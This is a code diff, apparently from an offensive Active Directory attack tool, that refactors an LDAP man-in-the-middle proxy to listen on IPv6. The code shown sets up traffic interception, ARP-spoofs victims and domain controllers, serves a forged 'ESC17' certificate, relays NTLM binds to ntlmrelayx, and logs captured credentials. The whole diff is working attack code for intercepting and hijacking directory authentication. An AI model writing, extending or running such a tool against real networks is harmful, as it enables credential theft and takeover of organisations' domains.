@@ -25,9 +25,8 @@ import time
 from ..certs import CertStore, upstream_context
 from ..logging_utils import cred, log
 from ..net import (ARPSpoofer, NetRedirect, Shutdown,
-                   exclude_targets, expand_targets)
+                   exclude_targets, expand_targets, is_ipv6, listen_socket, original_dst)
 
-SO_ORIGINAL_DST = 80
 STARTTLS_OID = b"1.3.6.1.4.1.1466.20037"
 
 
@@ -1270,8 +1269,7 @@ class LdapConn(threading.Thread):
         self._seized = False           # session seized by the shell -> we release the connection
 
     def _orig_dst(self):
-        data = self.client.getsockopt(socket.SOL_IP, SO_ORIGINAL_DST, 16)
-        return socket.inet_ntoa(data[4:8]), int.from_bytes(data[2:4], "big")
+        return original_dst(self.client)
 
     def _emit(self, r, peer):
         if r[0] == "simple":
@@ -1725,18 +1723,15 @@ def run(args):
         log.info("[RELAY] NTLM binds relayed to ntlmrelayx ldaprelayserver %s "
                  "(PR #2026)", LdapConn.relay_to)
 
-    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    srv.bind(("0.0.0.0", args.proxy_port))
-    srv.listen(100)
-    log.info("[TLS] LDAP MITM listening on :%d (ESC17 cert)", args.proxy_port)
+    srv = listen_socket(args.listen_addr, args.proxy_port)
+    log.info("[TLS] LDAP MITM listening on [%s]:%d (ESC17 cert)", args.listen_addr, args.proxy_port)
 
     only_set = {i.strip() for i in (args.only_ips or "").split(",") if i.strip()}
     only_set |= set(dc_map)                         # the --dc IPs are intercepted
     only_ips = sorted(only_set) or None
     if only_ips:
         log.info("[NET] targeted DCs: %s", ", ".join(only_ips))
-    redirect = NetRedirect(ports, args.proxy_port, only_ips)
+    redirect = NetRedirect(ports, args.proxy_port, only_ips, ipv6=is_ipv6(args.listen_addr))
     shutdown = Shutdown()
     spoofer = None
 
@@ -1754,7 +1749,7 @@ def run(args):
         # also poison the victims AGAINST the DCs (intra-/24 LDAP traffic = direct L2,
         # does not go through the gateway) - see the RDP mode.
         spoofer = ARPSpoofer(targets, args.gateway, args.interface,
-                             extra_peers=only_ips)
+                             extra_peers=[i for i in only_ips or [] if not is_ipv6(i)])
         spoofer.start()
         shutdown.register(spoofer.stop)
 
